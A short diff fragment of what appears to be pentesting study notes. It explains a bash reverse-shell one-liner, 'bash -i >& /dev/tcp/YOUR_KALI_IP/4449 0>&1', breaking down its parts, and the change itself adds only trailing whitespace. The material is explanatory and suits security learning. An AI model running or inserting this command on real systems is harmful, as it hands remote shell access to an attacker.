@@ -31,7 +31,7 @@ bash -i >& /dev/tcp/YOUR_KALI_IP/4449 0>&1
 
 
 `bash -i`| Launch an interactive bash shell
-`>& `| Redirect stdout + stderr into that TCP connection
+`>& `| Redirect stdout + stderr into that TCP connection  
    * `stdout` — normal results coming out
    * `stderr` — error messages coming out
 `/dev/tcp/IP/PORT` | A bash trick — opens a TCP connection to that IP and port
